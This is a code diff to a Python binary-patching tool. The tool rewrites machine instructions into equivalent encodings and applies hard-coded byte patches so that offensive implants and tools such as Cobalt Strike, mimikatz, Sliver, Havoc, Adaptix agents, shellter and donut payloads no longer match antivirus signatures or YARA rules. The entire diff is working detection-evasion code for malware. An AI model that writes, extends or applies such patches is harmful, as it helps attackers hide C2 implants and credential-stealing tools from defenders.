@@ -14,7 +14,7 @@ from collections import defaultdict
 MAX_WORKERS = os.cpu_count()
 
 md = Cs(CS_ARCH_X86, CS_MODE_64)
-md.detail = False  # turn off if you don't need it (faster)
+md.detail = False 
 
 def is_complex(insn):
     mnem = insn.mnemonic
@@ -50,7 +50,14 @@ def is_complex(insn):
         return True
     return False
 
-#already works
+# 64-bit general-purpose registers
+regs = ["rax", "rbx", "rbp", "rcx", "rdx", "rsi", "rdi","rsp", "r8", "r9", "r10", "r11", "r12", "r13", "r14", "r15"]
+    
+regs86 = ["eax", "ecx", "edx", "ebx", "esp", "ebp", "esi", "edi"]  
+
+regs16 = ["ax", "cx", "dx", "bx", "sp", "bp", "si", "di"] 
+
+altmnem = ["mov","cmp","add"]
 def find_twoins(prev, insn):
 
     if prev is not None:
@@ -78,12 +85,32 @@ def find_twoins(prev, insn):
                    xorcomplex.append(instr1 + "; " + instr2)
             except Exception:
                 pass
+        elif (prev.mnemonic in altmnem and prev.op_str[0:prev.op_str.index(",")] in regs and prev.op_str[prev.op_str.index(",")+2:] in regs) or (insn.mnemonic in altmnem and insn.op_str[0:insn.op_str.index(",")] in regs and insn.op_str[insn.op_str.index(",")+2:] in regs):
+            instr1 = prev.mnemonic + " " + prev.op_str
+            instr2 = insn.mnemonic + " " + insn.op_str
+            twoins = instr1 + "; " + instr2
+            altencodings.append(twoins)
 
+        elif (prev.mnemonic in altmnem and prev.op_str[0:prev.op_str.index(",")] in regs86 and prev.op_str[prev.op_str.index(",")+2:] in regs86) or (insn.mnemonic in altmnem and insn.op_str[0:insn.op_str.index(",")] in regs86 and insn.op_str[insn.op_str.index(",")+2:] in regs86):
+            instr1 = prev.mnemonic + " " + prev.op_str
+            instr2 = insn.mnemonic + " " + insn.op_str
+            twoins = instr1 + "; " + instr2
+            altencodings86.append(twoins)
+        elif (prev.mnemonic.startswith("jmp") and "word" in prev.op_str and insn.mnemonic == "nop" and "word" not in insn.op_str):
+            instr1 = prev.mnemonic + " " + prev.op_str
+            instr2 = insn.mnemonic + " " + insn.op_str
+            twoins = instr1 + "; " + instr2
+            jmptopush.append(twoins)
+       
     return insn
 
 movadd = []         
 movcomplex = []
 xorcomplex = []
+altencodings = []
+altencodings86 = []
+jmptopush = []
+movtopush = []
 
 def handle_pe(data, complexops):
     pe = pefile.PE(data=data, fast_load=True)
@@ -185,10 +212,6 @@ def patch_binary(data: bytes, patches):
 # Initialize Keystone
 ks = Ks(KS_ARCH_X86, KS_MODE_64)
 
-# 64-bit general-purpose registers
-regs = ["rax", "rbx", "rbp", "rcx", "rdx", "rsi", "rdi","rsp", "r8", "r9", "r10", "r11", "r12", "r13", "r14", "r15"]
-    
-regs86 = ["eax", "ecx", "edx", "ebx", "esp", "ebp", "esi", "edi"]  
 
 patches = []
 
@@ -268,8 +291,13 @@ def make_rex(w, r, x, b):
     if x: rex |= 0x02
     if b: rex |= 0x01
     return bytes([rex]) if rex != 0x40 else b''
+
+
+def modrm(mod, reg, rm):
+    return bytes([ (mod << 6) | (reg << 3) | rm ])
     
 ALT_ENCODINGS = []
+ALT_ENCODINGS86 = []
 
 for dst_i in range(16):
     for src_i in range(16):
@@ -292,17 +320,69 @@ for dst_i in range(16):
         alt2 = rex_89 + bytes([0x89, modrm_89])
 
         ALT_ENCODINGS.append((alt1, alt2))
+        
+        # cmp r64, r/m64 (3B)
+        modrm_3b = 0xC0 | (dst_lo << 3) | src_lo
+        rex_3b = 0x40 | 0x08 | (rex_r << 2) | rex_b
+        rex_3b = bytes([rex_3b]) if rex_3b != 0x40 else b''
+        alt1 = rex_3b + bytes([0x3B, modrm_3b])
 
+        # cmp r/m64, r64 (39)
+        modrm_39 = 0xC0 | (src_lo << 3) | dst_lo
+        rex_39_val = 0x40 | 0x08 | (((src_i >> 3) & 1) << 2) | ((dst_i >> 3) & 1)
+        rex_39 = bytes([rex_39_val]) if rex_39_val != 0x40 else b''
+        alt2 = rex_39 + bytes([0x39, modrm_39])
 
+        ALT_ENCODINGS.append((alt1, alt2))
+        
+         # add r64, r/m64 (03)
+        modrm_03 = 0xC0 | (dst_lo << 3) | src_lo
+        rex_03 = 0x40 | 0x08 | (rex_r << 2) | rex_b
+        rex_03 = bytes([rex_03]) if rex_03 != 0x40 else b''
+        alt1 = rex_03 + bytes([0x03, modrm_03])
 
-def patches_chunk(args, altencoding=False):
+        # add r/m64, r64 (01)
+        modrm_01 = 0xC0 | (src_lo << 3) | dst_lo
+        rex_01_val = 0x40 | 0x08 | (((src_i >> 3) & 1) << 2) | ((dst_i >> 3) & 1)
+        rex_01 = bytes([rex_01_val]) if rex_01_val != 0x40 else b''
+        alt2 = rex_01 + bytes([0x01, modrm_01])
+
+        ALT_ENCODINGS.append((alt1, alt2))
+    
+for dst_id in range(8):
+    for src_id in range(8):
+
+        # 8B form: mov dst, src
+        alt1 = b"\x8B" + modrm(3, dst_id, src_id)
+
+        # 89 form: mov src, dst (same logical move)
+        alt2 = b"\x89" + modrm(3, src_id, dst_id)
+
+        ALT_ENCODINGS86.append((alt1, alt2))
+        
+        # 3B form: cmp dst, src
+        alt1 = b"\x3B" + modrm(3, dst_id, src_id)
+
+        # 39 form: cmp src, dst (same logical move)
+        alt2 = b"\x39" + modrm(3, src_id, dst_id)
+
+        ALT_ENCODINGS86.append((alt1, alt2))
+
+        # 03 form: add dst, src
+        alt1 = b"\x03" + modrm(3, dst_id, src_id)
+
+        # 01 form: add src, dst (same logical move)
+        alt2 = b"\x01" + modrm(3, src_id, dst_id)
+
+        ALT_ENCODINGS86.append((alt1, alt2))
+
+def patches_chunk(args):
     compiled1, compiled2, combos = args
     local_patches = []
 
     for combo in combos:
         instr1, instr2 = generate_patch_string(compiled1, compiled2, combo)
-       
-        
+
         enc1 = encode(instr1)
         if not enc1:
             continue
@@ -318,23 +398,13 @@ def patches_chunk(args, altencoding=False):
                 enc2 += b"\x90" * difference
             else:
                 enc2 += b"\x87\xFF" * (difference // 2)        
-        if altencoding:
-            for base1, base2 in ALT_ENCODINGS:
-                alt1 = base1 + enc1
-                alt2 = base2 + enc2
-
-                if len(alt1) == len(alt2) and len(alt1) > 3:
-                    local_patches.append((alt2, alt1))
-
-                    # second variant
-                    local_patches.append((enc2 + base2, enc1 + base1))
-                    
-        else:
-            if len(enc1) != len(enc2) or len(enc1) <= 3:
-                continue
-            if "-s" in sys.argv and enc1.hex().count("0") > 6:
-               continue
-            local_patches.append((enc1, enc2))
+       
+                   
+        if len(enc1) != len(enc2) or len(enc1) <= 3:
+            continue
+        if "-s" in sys.argv and enc1.hex().count("0") > 6:
+            continue
+        local_patches.append((enc1, enc2))
 
     return local_patches
 
@@ -349,7 +419,7 @@ def chunked(iterable, size):
         yield chunk
 
 
-def generate_patches(regs, patterns, altencoding=False, chunk_size=200000):
+def generate_patches(regs, patterns, chunk_size=200000):
    
 
     # Ensure regs are strings
@@ -372,7 +442,7 @@ def generate_patches(regs, patterns, altencoding=False, chunk_size=200000):
             tasks.append((compiled1, compiled2, combos))
 
     with ProcessPoolExecutor(max_workers=MAX_WORKERS) as executor:
-        for res in executor.map(patches_chunk, tasks, itertools.repeat(altencoding)):
+        for res in executor.map(patches_chunk, tasks):
             patches.extend(res)
 
     return patches
@@ -390,6 +460,9 @@ def minusconverter(val):
 
     return f"0x{val_int:016X}"
     
+    
+
+
 def main():
     print('''                                                                                                  
 @@@@@@@   @@@@@@@@   @@@@@@   @@@@@@@  @@@@@@@   @@@   @@@@@@@  @@@@@@@@       @@@@@@@   @@@ @@@  
@@ -407,11 +480,10 @@ def main():
         print(f"Usage: {sys.argv[0]} <binary>")
         print("-h for usage and flags")
         print("-v for Verbose mode")
-        print("-s for Safer mode, normal mode already mostly safe but still may break some binaries")
+
         sys.exit(1)
 
     filename = sys.argv[1]
-
     with open(filename, "rb") as f:
         data = f.read()
     
@@ -423,14 +495,34 @@ def main():
     if ("-s" in sys.argv):
         print("[*] Using safer mode")
     complexops = []
+    bin_flag = False
     if is_pe(data):
         print("[+] Detected PE file")
+        
         handle_pe(data, complexops)
     else:
         print("[+] Treating as raw binary")
-        handle_raw(data, complexops)
-    
-    
+        bin_flag = True
+        file_size = os.path.getsize(sys.argv[1])
+        if file_size < 10000:
+            handle_raw(data, complexops)
+        else: 
+            chunk = len(data) // 6
+            
+            data1 = data[:chunk]
+            data2 = data[chunk:2 * chunk]
+            data3 = data[2 * chunk:3 * chunk]
+            data4 = data[3 * chunk:4 * chunk]
+            data5 = data[4 * chunk:5 * chunk]
+            data6 = data[5 * chunk:]  # Includes any remainder
+            
+            handle_raw(data1, complexops)
+            handle_raw(data2, complexops)
+            handle_raw(data3, complexops)
+            handle_raw(data4, complexops)
+            handle_raw(data5, complexops)
+            handle_raw(data6, complexops)
+        
     bytelist = []
     
     movdlist = []
@@ -445,20 +537,22 @@ def main():
         (arit.startswith("add") or arit.startswith("sub"))
         and "[" not in arit
         and "fff" not in arit
+        and "f3f4" not in arit
         and "-" not in arit
         and "0x" in arit
         ):
             bytelist.append(arit)
-        elif arit.startswith("mov ") and "byte ptr" in arit and arit.count("+") > 1 and "rsp" not in arit:
+        elif arit.startswith("mov ") and " ptr" in arit and arit.count("+") > 0 and "rsp" not in arit and "+ r" in arit:
             if "*1" in arit or "*" not in arit:
                 movshift.append(arit)
         elif arit.startswith("mov") and "xmm" in arit:
             movdlist.append(arit)
-        elif arit.startswith("movzx") and "word ptr" in arit:
+        elif arit.startswith("movzx") and "word ptr" in arit and "*" not in arit:
             movx.append(arit)
         else:
             filtered.append(arit)
-
+    
+    bytelist.append("sub rsp, 0x4f8")
     complexops = filtered
     
     if len(complexops) > 40:
@@ -496,12 +590,13 @@ def main():
         ("push {a}; mov {a},{b}", "push {a}; push {b}; pop {a}"),
         ("mov {a},{b}; push {a}", "push {b}; pop {a}; push {a}"),
         ("mov {a},{b}; mov {c},{b}", "mov {a},{b}; push {b}; pop {c}"),
-        ("mov {a},{b}; mov {c},{d}", "mov {a},{b}; push {d}; pop {c}"),
+        ("mov {a},{b}; mov {c},{b}", "mov {a},{b}; push {b}; pop {c}"),
+        ("mov {a},{b}; mov {c},{a}", "mov {a},{b}; push {a}; pop {c}"),
         ("push {a}; xor {b},{b}", "push {a}; sub {b},{b}"),
         ("xor {a},{a}; dec {a}", "or {a},0xffffffffffffffff"),
-        ("lea {a}, [{b} + {c}]", "lea {a}, [{c} + {b}]"),
+        ("lea {a}, [{b} + {c}]", "lea {a}, [{c} + {b}]"), 
         ("push {a}; jmp {b}", "push {a}; push {b}; ret"),
-        ("mov {a},QWORD PTR [{a}]; test {a},{a}", "mov {a},QWORD PTR [{a}]; or {a},{a}"),
+        ("mov {a},QWORD PTR [{a}]; test {a},{a}", "mov {a},QWORD PTR [{a}]; and {a},{a}"),
         ("cmp {a}, 0", "test {a},{a}"),
         
     ]
@@ -514,16 +609,27 @@ def main():
     allregpatterns = [
         ("xor {a},{a}; xor {b},{b}", "sub {a},{a}; sub {b},{b}"),
         ("mov {a},{b}; xor {c},{c}", "mov {a},{b}; sub {c},{c}"),
+        ("mov {a},{b}; test {c},{c}", "mov {a},{b}; and {c},{c}"),
         ("xor {c},{c}; mov {a},{b}", "sub {c},{c}; mov {a},{b}"),
+        ("xor {a}d,{a}d; mov {b}d,{a}d", "xor {a}d,{a}d; mov {b},{a}"),
+
     ]
     
     
     if ("-s" not in sys.argv):
         generate_patches(allreg, allregpatterns)
         
+
+            
+        specificpatterns = [
+            #helps with havoc
+            ("xor e{a},e{a}; movsxd r{b},e{a}", "sub e{a},e{a}; mov r{b},r{a}"),
+        ]
+        
+        generate_patches(regs16, specificpatterns)
+        
         #convert add into sub operations and convert the immediate to minus (and vice versa)
         for b in bytelist:
-            
             if b[7].isalpha():
                 split = 10
             elif b[6] == ",":
@@ -541,7 +647,8 @@ def main():
             enc1 = encode(f"{b}")
             enc2 = encode(f"{half}{minus}")
             if enc1 and enc2 and len(enc1) == len(enc2) and len(enc1) > 3 and len(enc1) < 9:
-                patches.append((enc1, enc2))  
+                patches.append((enc1, enc2))
+                 
 
     
         # convert sse to avx
@@ -560,6 +667,8 @@ def main():
         #Handle cases where mov and xor instructions are next to intructions that cant be put into patterns easily (example mov rax, rcx; je 0x12)
 
         for b in list(set(movcomplex)):
+            if ("lea " in b and "rip" in b) or ("call " in b and "rip" in b) or ("rsp, 0x28" in b) or ("lea" in b and "rbp" in b):
+                continue
             split = b.split(";")
             movop = split[0]
             if "mov" in split[1]:
@@ -588,9 +697,8 @@ def main():
             
             if enc1 and enc2 and len(enc1) == len(enc2) and len(enc1) > 3:
                 patches.append((enc1, enc2))
-                continue
         
-        for b in xorcomplex:
+        for b in list(set(xorcomplex)):
             split = b.split(";")
             xorop = split[0]
             if "xor" in split[1]:
@@ -604,10 +712,9 @@ def main():
             
             if enc1 and enc2 and len(enc1) == len(enc2) and len(enc1) > 3:
                 patches.append((enc1, enc2))
-
-        # shift places of instructions like mov dl,BYTE PTR [rbx+rax*1+0x1] to mov dl,BYTE PTR [rax+rbx*1+0xf0] resulting in different encoding
+        
+        # shift places of instructions like mov dl,BYTE PTR [rbx+rax*1+0x1] to mov dl,BYTE PTR [rax+rbx*1+0x1] resulting in different encoding
         for b in movshift:
-            
             bracket = mem_pattern.findall(b)
             reg = reg_pattern.findall(" ".join(bracket))
             shift = b.replace(f"{reg[0]} + {reg[1]}",f"{reg[1]} + {reg[0]}")
@@ -616,7 +723,7 @@ def main():
     
             if enc1 and enc2 and len(enc1) == len(enc2) and len(enc1) > 3:
                 patches.append((enc1, enc2))
-                
+
        
         for b in movx:
             alt = b.replace("zx","sx")
@@ -624,7 +731,8 @@ def main():
             enc2 = encode(alt)
             if enc1 and enc2 and len(enc1) == len(enc2) and len(enc1) > 3:
                 patches.append((enc1, enc2))
-          
+                
+
         #rewrite instructions like mov rdx, qword ptr [rbp - 0x10]; add rdx, rcx into mov rdx, rcx; add rdx, qword ptr [rbp - 0x10]
               
         for b in movadd:
@@ -639,46 +747,27 @@ def main():
             
             if enc1 and enc2 and len(enc1) == len(enc2) and len(enc1) > 3:
                 patches.append((enc1, enc2))
-                
         
+        #convert jumps nop into push ret, helpful for cobaltstrike
+        for j in jmptopush:
+            enc1 = encode(j)
+            enc2 = encode(j.replace("jmp", "push").replace("nop", "ret"))        
+            if enc1 and enc2 and len(enc1) == len(enc2) and len(enc1) > 3:
+                patches.append((enc1, enc2))
+                    
         # patterns + most common instructions that cant be easily put into patterns (m)
                 
         complexpatterns = []
         
         for m in complexops:             
             complexpatterns.extend([
-            (f"test {{a}},{{a}}; {m}", f"or {{a}},{{a}}; {m}"),
+            (f"test {{a}},{{a}}; {m}", f"and {{a}},{{a}}; {m}"),
+            (f"{m}; test {{a}},{{a}}", f"{m}; and {{a}},{{a}}"),
             (f"{m}; add {{a}},{{a}}", f"{m}; shl {{a}}, 1"),
             ])
             
         generate_patches(allreg, complexpatterns)
-    
-    
-    #manual patches, feel free to add super specific patches
-    
-    patches.extend([
-    
-        #donut
-        (b"\x33\xC0\xEB\x08", b"\x29\xC0\xEB\x08"),
-        (b"\x74\x14\x33\xD2", b"\x74\x14\x29\xD2"),
-
-        #cobaltstrike
-        (b"\x48\x89\xC2\x83\xE2\x03", b"\x50\x5A\x90\x83\xE2\x03"),
         
-        #adaptix agent.x64.bin
-        (b"\x0F\xB6\x55\x12\x88\x10",b"\x0F\xBE\x55\x12\x88\x10"),
-        
-        #mimikatz
-        (b"\x01\x00\x00\xC0\x48\x85\xC9", b"\x01\x00\x00\xC0\x48\x09\xC9"),
-        (b"\x24\x02\x0F\x84\x00\x00", b"\x24\x02\x0F\x84\x00\x01"),
-        (b"\x05\x02\x0F\x0D\x09", b"\x2D\xFE\xF0\xF2\xF6"),
-        (b"\x24\x43\x72\x64\x41\x48\xFF\x15", b"\x24\x43\x72\x64\x41\x48\x00\x15"),
-        (b"\xF3\x0F\x6F\x6C\x24\x30", b"\xC5\xFA\x6F\x6C\x24\x30"),
-        (b"\x48\x8B\xCA\xF3", b"\x48\x89\xD1\xF3"),
-
-        #Adaptix Fragtor yara rule
-        (b"\x8B\x45\xFC\x01\xC2", b"\x90\x03\x55\xFC\x90"),
-    ])
     
     patched, total = patch_binary(data, patches)
     ftotal = total
@@ -691,28 +780,99 @@ def main():
     with open(filename, "rb") as f:
         data = f.read()
         
-    altencoding_patterns = [
-        ("mov {a},{b}", "mov {a},{b}"),
-        ("xor {a},{a}", "xor {a},{a}"),
-        ("push {a}; pop {b}", "push {a}; pop {b}"),
-        ("div {a}", "div {a}"),
-        ("inc {a}", "inc {a}")
-    ]
+    
 
-    generate_patches(allreg, altencoding_patterns, altencoding=True)
     print("[+] Applying alternative encoding")
 
-    patched, total = patch_binary(data, patches)
+    #manual patches, feel free to add super specific patches
     
-    if total == 0:
-        l2 = [(y, x) for (x, y) in ALT_ENCODINGS]
-        ALT_ENCODINGS.clear()
-        ALT_ENCODINGS.extend(l2)
-        generate_patches(allreg, altencoding_patterns, altencoding=True)
-        patched, total = patch_binary(data, patches)
-    ftotal = ftotal + total
-    print(f"[+] Total applied patches: {ftotal}")
+    patches.extend([
+        #donut
+        (b"\x33\xC0\xEB\x08", b"\x29\xC0\xEB\x08"),
+        (b"\x74\x14\x33\xD2", b"\x74\x14\x29\xD2"),
 
+        #cobaltstrike
+        (b"\x48\x89\xC2\x83\xE2\x03", b"\x50\x5A\x90\x83\xE2\x03"),
+        (b"\x25\x63\x25\x63\x25\x63\x25\x63\x25\x63\x25\x63\x25\x63\x25\x63\x25\x63\x4D\x53\x53\x45\x2D\x25\x64\x2D\x73\x65\x72\x76\x65\x72", b"\x25\x63\x25\x63\x25\x63\x25\x63\x25\x63\x25\x63\x25\x63\x25\x63\x25\x63\x41\x53\x53\x45\x2D\x25\x64\x2D\x73\x65\x72\x76\x65\x72"),
+        
+        #mimikatz
+        (b"\x01\x00\x00\xC0\x48\x85\xC9", b"\x01\x00\x00\xC0\x48\x09\xC9"),
+        (b"\x24\x02\x0F\x84\x00\x00", b"\x24\x02\x0F\x84\x00\x01"),
+        (b"\x05\x02\x0F\x0D\x09", b"\x2D\xFE\xF0\xF2\xF6"),
+        (b"\x24\x43\x72\x64\x41\x48\xFF\x15", b"\x24\x43\x72\x64\x41\x48\x00\x15"),
+        (b"\xF3\x0F\x6F\x6C\x24\x30", b"\xC5\xFA\x6F\x6C\x24\x30"),
+        (b"\x48\x8B\xCA\xF3", b"\x48\x89\xD1\xF3"),
+    
+        #shellter
+        (b"\x4D\x08\x83\xC1\x01", b"\x4D\x08\x83\xE9\xFF"),
+        (b"\x8B\x4D\xFC\x8B\x91\x00\x01\x00\x00\x89\x55\xF4\x8B\x45\xFC", b"\x48\x8B\x4D\xFC\x8B\x91\x00\x01\x00\x00\x89\x55\xF4\x89\xC8"),
+        
+        
+        #sliver
+        (b"\x29\x2E\x47\x65\x74\x45\x6E\x61\x62\x6C\x65\x50\x54\x59", b"\x29\x2E\x47\x65\x74\x45\x6E\x41\x62\x6C\x65\x50\x54\x59"),
+        (b"\x52\x65\x71\x29\x2E", b"\x52\xE9\x71\x29\x2E"),
+        (b"\x29\x2E\x53\x65\x74", b"\x29\x2E\x53\xE9\x74"),
+        
+        #havoc command table
+        (b"\x0C\x00\x00\x00\x00\x00\x00\x00\x80\x61\x00\x40\x01\x00\x00\x00\x0F\x00\x00\x00\x00\x00\x00\x00\x60\x3D\x00\x40\x01\x00\x00\x00", b"\x0F\x00\x00\x00\x00\x00\x00\x00\x60\x3D\x00\x40\x01\x00\x00\x00\x0C\x00\x00\x00\x00\x00\x00\x00\x80\x61\x00\x40\x01\x00\x00\x00"),
+        
+         #adaptix agent.x64.bin
+        (b"\xFF\xD2\x0F\xB7\x44\x24\x28", b"\x52\xC3\x0F\xB7\x44\x24\x28"),  
+        (b"\x0F\xB6\x55\x12\x88\x10",b"\x0F\xBE\x55\x12\x88\x10"),
+        (b"\x8B\x50\x10\x8B\x45\xFC\x01\xC2", b"\x8B\x50\x10\x90\x03\x55\xFC\x90"),
+        (b"\xFF\xD2\x0F\xB7\x44\x24\x28\x66\x3B", b"\xFF\xD2\x66\x8B\x44\x24\x28\x66\x3B"),
+        (b"\x06\x00\x00\x0F\xB6\x11\x48\xFF\xC1\x85\xD2\x74\x14\x44\x8D\x42", b"\x06\x00\x00\x0F\xB6\x11\x48\xFF\xC1\x21\xD2\x74\x14\x44\x8D\x42"),
+        (b"\x48\x8B\x45\xF8\xBA\x44\xB1\x52\x16\x48\x89\xC1",b"\xBA\x43\xB1\x52\x16\xFF\xC2\x90\x48\x8B\x4D\xF8"),
+        (b"\x48\x8B\x45\xF8\xBA\x24\x5C\x07\x90\x48\x89\xC1",b"\xBA\x23\x5C\x07\x90\xFF\xC2\x90\x48\x8B\x4D\xF8"),
+        (b"\xBA\x76\x63\xCE\x63\x56\x59\x90\x48\x89\xC5",b"\xBA\x75\x63\xCE\x63\xFF\xC2\x56\x59\x50\x5D"),     
+        
+        #Adaptix Fragtor yara rule
+        (b"\x8B\x45\xFC\x01\xC2", b"\x90\x03\x55\xFC\x90"),
+
+        #Adaptix comms
+        (b"\xD1\x65\xF8\x83\x7D\xF4\x1F\x7E\x17\x8B\x55\xE4", b"\xD1\x65\xF8\x83\x7D\xF4\x1F\x7C\x17\x8B\x55\xE4"),
+        (b"\x8D\x82\xA0\x05\x00\x00\x89\x44\x24\x3C\xEB\x07", b"\x8D\x82\xA0\x05\x00\x00\x89\x44\x04\x3C\xEB\x07"),
+       
+       
+    ])
+
+    for e in altencodings:
+        enc = encode(e)
+        count = 0
+        if not enc or len(enc) < 4:
+                continue
+                
+        for a,b in ALT_ENCODINGS:
+            if a in enc:
+                final = enc.replace(a,b)
+                count = count + 1
+            elif b in enc and count == 0:
+                final = enc.replace(b,a)
+            else:
+                continue
+            patches.append((enc,final))
+            
+    for e in altencodings86:
+        enc = encode(e)
+        count = 0
+        if not enc or len(enc) < 4:
+                continue
+                
+        for a,b in ALT_ENCODINGS:
+            if a in enc:
+                final = enc.replace(a,b)
+                count = count + 1
+            elif b in enc and count == 0:
+                final = enc.replace(b,a)
+            else:
+                continue
+            patches.append((enc,final))    
+            
+    patched, total = patch_binary(data, patches)
+    ftotal = ftotal + total
+    
+    print(f"[+] Total applied patches: {ftotal}")
+   
     with open(filename, "wb") as f:
         f.write(patched)
     
